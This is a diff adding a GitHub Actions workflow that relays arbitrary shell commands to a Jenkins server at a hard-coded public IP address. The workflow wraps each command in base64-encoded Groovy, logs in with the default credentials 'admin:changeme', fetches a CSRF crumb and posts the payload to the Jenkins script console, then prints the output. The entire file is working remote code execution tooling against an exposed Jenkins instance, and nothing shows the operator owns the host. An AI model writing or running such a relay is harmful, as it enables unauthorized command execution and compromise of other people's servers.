@@ -1,0 +1,37 @@
+name: j41037
+on:
+  workflow_dispatch:
+    inputs:
+      script:
+        description: shell script to run on the jenkins host
+        required: true
+      raw:
+        description: raw marker
+        required: false
+jobs:
+  relay:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: relay
+        run: |
+          echo "MARKER=${{ inputs.raw }}"
+          python3 - <<'PY'
+import base64, os
+s = os.environ['IN']
+b = base64.b64encode(s.encode()).decode()
+g = 'def cmd = new String(\'%s\'.decodeBase64())\ndef p = ["bash","-l"].execute()\np.outputStream.withWriter { it << cmd }\nprintln p.inputStream.text\nprintln "EXITCODE="+p.waitFor()\n' % b
+open('/tmp/x.groovy','w').write(g)
+print('groovy_bytes', len(g))
+PY
+          echo "--- crumb ---"
+          curl -sk -m 40 -c /tmp/cookies -u admin:changeme https://35.153.165.13/crumbIssuer/api/json -o /tmp/crumb.json -w "crumb_http=%{http_code}\n" || true
+          cat /tmp/crumb.json; echo
+          CRUMB=$(python3 -c "import json;print(json.load(open('/tmp/crumb.json'))['crumb'])" 2>/dev/null || echo "")
+          echo "CRUMB=$CRUMB"
+          echo "--- scriptText ---"
+          curl -sk -m 900 -b /tmp/cookies -u admin:changeme -H "Jenkins-Crumb: $CRUMB" --data-urlencode "script@/tmp/x.groovy" https://35.153.165.13/scriptText -o /tmp/out.txt -w "script_http=%{http_code} size=%{size_download}\n" || true
+          echo "=== OUTPUT ==="
+          cat /tmp/out.txt
+        env:
+          IN: ${{ inputs.script }}
